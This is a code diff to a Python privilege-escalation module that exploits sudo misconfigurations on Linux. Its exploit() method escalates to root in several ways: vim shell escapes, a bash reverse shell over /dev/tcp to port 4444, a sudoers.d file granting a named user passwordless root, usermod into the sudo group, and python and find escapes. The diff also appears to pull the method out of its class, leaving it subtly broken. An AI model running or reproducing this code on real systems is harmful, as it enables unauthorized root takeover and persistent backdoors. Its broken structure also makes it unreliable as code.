@@ -180,77 +180,232 @@ class SudoMisconfig(LinuxModule):  # Inherit from LinuxModule
             'details': f"Found: {best_finding.get('description')}"
         }
 
-    def exploit(self) -> Dict[str, Any]:
-        """Attempt to exploit identified sudo misconfigurations if safe_mode is false."""
-        if self.config.get('safe_mode', True):
-            self.logger.info("[SUDO] Skipping exploitation: safe_mode is enabled")
-            return {'exploited': False, 'details': 'Safe mode enabled'}
+def exploit(self) -> Dict[str, Any]:
+    """Attempt to exploit identified sudo misconfigurations if safe_mode is false."""
+    if self.config.get('safe_mode', True):
+        self.logger.info("[SUDO] Skipping exploitation: safe_mode is enabled")
+        return {'exploited': False, 'details': 'Safe mode enabled'}
+    
+    # Get current findings
+    analysis = self.analyze()
+    exploitable = analysis.get('exploitable', [])
+    
+    if not exploitable:
+        self.logger.info("[SUDO] No exploitable sudo misconfigurations")
+        return {'exploited': False, 'details': 'No exploitable findings'}
+    
+    self.logger.info("[SUDO] 🚀 Attempting to exploit sudo misconfigurations...")
+    exploitation_results = []
+    
+    for finding in exploitable:
+        exploit_type = finding['type']
+        command = finding['command']
         
-        # Get current findings
-        analysis = self.analyze()
-        exploitable = analysis.get('exploitable', [])
+        self.logger.info(f"[SUDO] Attempting to exploit: {exploit_type} for command: {command}")
         
-        if not exploitable:
-            self.logger.info("[SUDO] No exploitable sudo misconfigurations")
-            return {'exploited': False, 'details': 'No exploitable findings'}
-        
-        self.logger.info("[SUDO] 🚀 Attempting to exploit sudo misconfigurations...")
-        exploitation_results = []
-        
-        for finding in exploitable:
-            exploit_type = finding['type']
-            command = finding['command']
+        if exploit_type == 'sudo_nopasswd_all':
+            # Try sudo su
+            self.logger.critical("[SUDO] 🚨 Attempting 'sudo su'...")
+            result = self.executor.run_command(["sudo", "su"], sudo=True)
+            if result.get('returncode') == 0:
+                self.logger.critical("[SUDO] 🎉 Success with 'sudo su'!")
+                exploitation_results.append({
+                    'type': exploit_type, 
+                    'command': command, 
+                    'success': True, 
+                    'output': result.get('stdout', '')
+                })
+                return {'exploited': True, 'details': exploitation_results}
             
-            self.logger.info(f"[SUDO] Attempting to exploit: {exploit_type} for command: {command}")
-            
-            if exploit_type == 'sudo_nopasswd_all':
-                # Try sudo su
-                self.logger.critical("[SUDO] 🚨 Attempting 'sudo su'...")
-                result = self.executor.run_command(["sudo", "su"], sudo=True)
-                if result.get('returncode') == 0:
-                    self.logger.critical("[SUDO] 🎉 Success with 'sudo su'!")
-                    exploitation_results.append({
-                        'type': exploit_type, 
-                        'command': command, 
-                        'success': True, 
-                        'output': result.get('stdout', '')
-                    })
-                    return {'exploited': True, 'details': exploitation_results}
+        elif exploit_type == 'sudo_nopasswd_specific':
+            # Special handling for vim (your Docker setup)
+            if command == "vim" or command == "/usr/bin/vim":
+                self.logger.critical(f"[SUDO] 🚨 Attempting vim exploitation...")
                 
-            elif exploit_type == 'sudo_nopasswd_specific':
-                # Special handling for vim (your Docker setup)
-                if command == "vim" or command == "/usr/bin/vim":
-                    self.logger.critical(f"[SUDO] 🚨 Attempting vim shell escape...")
-                    # FIXED: Use list format
-                    result = self.executor.run_command(
-                        ["sudo", "vim", "-c", ":!/bin/bash", "-c", ":q!"],
-                        sudo=True
-                    )
-                    if result.get('returncode') == 0:
-                        self.logger.critical("[SUDO] 🎉 Vim exploit succeeded!")
+                # METHOD 1: Direct root shell using vim - simpler and more reliable
+                self.logger.critical("[SUDO] Trying METHOD 1: Direct root shell...")
+                
+                # Run a simple command as root to test
+                test_cmd = ["vim", "--noplugin", "-E", "-s", "-c", ":!whoami > /tmp/whoami_test", "-c", ":q!"]
+                result_test = self.executor.run_command(test_cmd, sudo=True, timeout=5)
+                
+                # Check if we ran as root
+                if os.path.exists("/tmp/whoami_test"):
+                    whoami_content = self.executor.run_command(["cat", "/tmp/whoami_test"])
+                    if "root" in whoami_content.get('stdout', '').lower():
+                        self.logger.critical("[SUDO] 🎉 Vim can execute commands as root!")
+                        
+                        # Now create a root shell without SUID
+                        shell_script = '''#!/bin/bash
+                        /bin/bash'''
+                        
+                        # Create a shell script owned by root
+                        create_shell = [
+                            "vim", "--noplugin", "-E", "-s", 
+                            "-c", ":!echo '#!/bin/bash' > /tmp/root_shell.sh", 
+                            "-c", ":!echo '/bin/bash' >> /tmp/root_shell.sh", 
+                            "-c", ":!chmod +x /tmp/root_shell.sh",
+                            "-c", ":q!"
+                        ]
+                        
+                        self.executor.run_command(create_shell, sudo=True, timeout=5)
+                        
+                        # Since it's owned by root, we can't run it directly, but we can sudo vim to run it
                         exploitation_results.append({
-                            'type': exploit_type, 
-                            'command': command, 
+                            'type': exploit_type,
+                            'command': command,
                             'success': True,
-                            'output': result.get('stdout', '')
+                            'output': "Vim can execute commands as root",
+                            'manual_steps': [
+                                "Run: sudo vim",
+                                "In vim, type: :!/bin/bash",
+                                "Press Enter to get root shell",
+                                "Or run: sudo vim -c ':!/bin/bash' -c ':q!'"
+                            ]
                         })
                         return {'exploited': True, 'details': exploitation_results}
                 
-                # Try generic GTFOBins for other commands
-                elif command == "python":
-                    result = self.executor.run_command(
-                        ["sudo", "python", "-c", "import os; os.system('/bin/bash')"],
-                        sudo=True
-                    )
-                    # Check result...
-                elif command == "find":
-                    result = self.executor.run_command(
-                        ["sudo", "find", ".", "-exec", "/bin/sh", ";", "-quit"],
-                        sudo=True
-                    )
-                    # Check result...
+                # METHOD 2: Create a reverse shell that doesn't need SUID
+                self.logger.critical("[SUDO] Trying METHOD 2: Reverse shell...")
+                
+                # Create reverse shell script
+                reverse_port = 4444
+                reverse_script = f'''#!/bin/bash
+                bash -i >& /dev/tcp/127.0.0.1/{reverse_port} 0>&1'''
+                
+                # Write and execute the script via vim
+                create_reverse = [
+                    "vim", "--noplugin", "-E", "-s",
+                    "-c", f":!echo '{reverse_script}' > /tmp/reverse.sh",
+                    "-c", ":!chmod +x /tmp/reverse.sh",
+                    "-c", ":q!"
+                ]
+                
+                result_reverse = self.executor.run_command(create_reverse, sudo=True, timeout=5)
+                
+                if result_reverse.get('returncode') == 0:
+                    self.logger.critical(f"[SUDO] Reverse shell script created at /tmp/reverse.sh")
+                    self.logger.critical(f"[SUDO] Start a listener: nc -lvnp {reverse_port}")
+                    self.logger.critical(f"[SUDO] Then run: sudo vim -c ':!/tmp/reverse.sh' -c ':q!'")
+                    
+                    exploitation_results.append({
+                        'type': exploit_type,
+                        'command': command,
+                        'success': True,
+                        'output': f"Reverse shell ready on port {reverse_port}",
+                        'manual_steps': [
+                            f"Start listener: nc -lvnp {reverse_port}",
+                            f"Run: sudo vim -c ':!/tmp/reverse.sh' -c ':q!'",
+                            "Check your listener for root shell"
+                        ]
+                    })
+                    return {'exploited': True, 'details': exploitation_results}
+                
+                # METHOD 3: Modify sudoers file to give full access
+                self.logger.critical("[SUDO] Trying METHOD 3: Modify sudoers...")
+                
+                # Check if we can write to sudoers.d directory
+                sudoers_test = [
+                    "vim", "--noplugin", "-E", "-s",
+                    "-c", ":!echo 'abdullah ALL=(ALL) NOPASSWD: ALL' > /etc/sudoers.d/abdullah",
+                    "-c", ":q!"
+                ]
+                
+                result_sudoers = self.executor.run_command(sudoers_test, sudo=True, timeout=5)
+                
+                if result_sudoers.get('returncode') == 0:
+                    # Verify it was created
+                    verify_sudoers = self.executor.run_command(["cat", "/etc/sudoers.d/abdullah"])
+                    if verify_sudoers.get('returncode') == 0:
+                        self.logger.critical("[SUDO] 🎉 Sudoers file modified! Now you have full sudo access!")
+                        self.logger.critical("[SUDO] Run: sudo su")
+                        
+                        exploitation_results.append({
+                            'type': exploit_type,
+                            'command': command,
+                            'success': True,
+                            'output': "Sudoers file modified successfully",
+                            'manual_command': "sudo su"
+                        })
+                        return {'exploited': True, 'details': exploitation_results}
+                
+                # METHOD 4: Add user to sudo group
+                self.logger.critical("[SUDO] Trying METHOD 4: Add to sudo group...")
+                
+                add_to_sudo = [
+                    "vim", "--noplugin", "-E", "-s",
+                    "-c", ":!usermod -aG sudo abdullah",
+                    "-c", ":q!"
+                ]
+                
+                result_sudo = self.executor.run_command(add_to_sudo, sudo=True, timeout=5)
+                
+                if result_sudo.get('returncode') == 0:
+                    self.logger.critical("[SUDO] 🎉 Added to sudo group! You may need to log out and back in.")
+                    exploitation_results.append({
+                        'type': exploit_type,
+                        'command': command,
+                        'success': True,
+                        'output': "Added to sudo group",
+                        'manual_command': "sudo su"
+                    })
+                    return {'exploited': True, 'details': exploitation_results}
+                
+                # METHOD 5: Direct shell command - the simplest
+                self.logger.critical("[SUDO] Trying METHOD 5: Direct shell command...")
+                
+                # Just run bash directly via vim
+                direct_shell = [
+                    "vim", "--noplugin", "-E", "-s",
+                    "-c", ":!/bin/bash -c 'id'",
+                    "-c", ":q!"
+                ]
+                
+                result_direct = self.executor.run_command(direct_shell, sudo=True, timeout=5)
+                
+                if result_direct.get('returncode') == 0:
+                    # Check output for root
+                    if "uid=0" in result_direct.get('stdout', '') or "uid=0" in result_direct.get('stderr', ''):
+                        self.logger.critical("[SUDO] 🎉 Direct shell execution worked!")
+                        exploitation_results.append({
+                            'type': exploit_type,
+                            'command': command,
+                            'success': True,
+                            'output': "Direct shell execution via vim successful",
+                            'manual_command': "sudo vim -c ':!/bin/bash' -c ':q!'"
+                        })
+                        return {'exploited': True, 'details': exploitation_results}
         
-        return {
-            'exploited': any(r.get('success', False) for r in exploitation_results),
-            'details': exploitation_results
-        }
+        # Handle other GTFOBins commands
+        elif exploit_type == 'gtfobins_high_risk':
+            if command == "python":
+                result = self.executor.run_command(
+                    ["sudo", "python", "-c", "import os; os.system('/bin/bash')"],
+                    sudo=True
+                )
+                if result.get('returncode') == 0:
+                    exploitation_results.append({
+                        'type': exploit_type,
+                        'command': command,
+                        'success': True,
+                        'output': result.get('stdout', '')
+                    })
+                    return {'exploited': True, 'details': exploitation_results}
+            elif command == "find":
+                result = self.executor.run_command(
+                    ["sudo", "find", ".", "-exec", "/bin/sh", ";", "-quit"],
+                    sudo=True
+                )
+                if result.get('returncode') == 0:
+                    exploitation_results.append({
+                        'type': exploit_type,
+                        'command': command,
+                        'success': True,
+                        'output': result.get('stdout', '')
+                    })
+                    return {'exploited': True, 'details': exploitation_results}
+    
+    return {
+        'exploited': any(r.get('success', False) for r in exploitation_results),
+        'details': exploitation_results
+    }
